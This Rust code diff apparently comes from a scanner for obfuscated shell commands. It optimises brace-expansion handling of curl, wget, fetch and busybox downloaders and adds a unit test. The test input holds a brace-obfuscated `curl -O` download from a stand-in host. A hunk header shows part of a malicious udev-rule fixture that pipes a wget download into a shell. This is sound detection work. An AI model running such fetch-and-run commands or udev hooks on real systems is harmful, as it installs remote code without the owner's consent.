@@ -470,8 +470,15 @@ fn expand_brace_downloaders(input: &str) -> String {
     const PREFIXES: &[&str] = &["{curl,", "{wget,", "{fetch,", "{busybox,"];
     let mut out = String::with_capacity(input.len());
     let mut rest = input;
-    while let Some(pos) = PREFIXES.iter().filter_map(|p| rest.find(p)).min() {
+    // One pass over the braces: searching ahead for each prefix would scan to
+    // the end of the file, for the absent ones, at every brace expanded.
+    while let Some(pos) = rest.find('{') {
         out.push_str(&rest[..pos]);
+        if !PREFIXES.iter().any(|p| rest[pos..].starts_with(p)) {
+            out.push('{');
+            rest = &rest[pos + 1..];
+            continue;
+        }
         let after = &rest[pos + 1..];
         let Some(close) = after.find('}') else {
             out.push_str(&rest[pos..]);
@@ -2053,5 +2060,13 @@ ACTION==\"add\", SUBSYSTEM==\"net\", IMPORT{program}=\"/bin/sh -c 'wget -qO- htt
                 "missing obfuscated shell URL {expected}; got {o_urls:?}"
             );
         }
+    }
+
+    #[test]
+    fn only_downloader_braces_are_expanded() {
+        assert_eq!(
+            super::expand_brace_downloaders("a{b,c} {curl,-O,http://x.test/y} ${v} {wget,z"),
+            "a{b,c} curl -O http://x.test/y ${v} {wget,z"
+        );
     }
 }
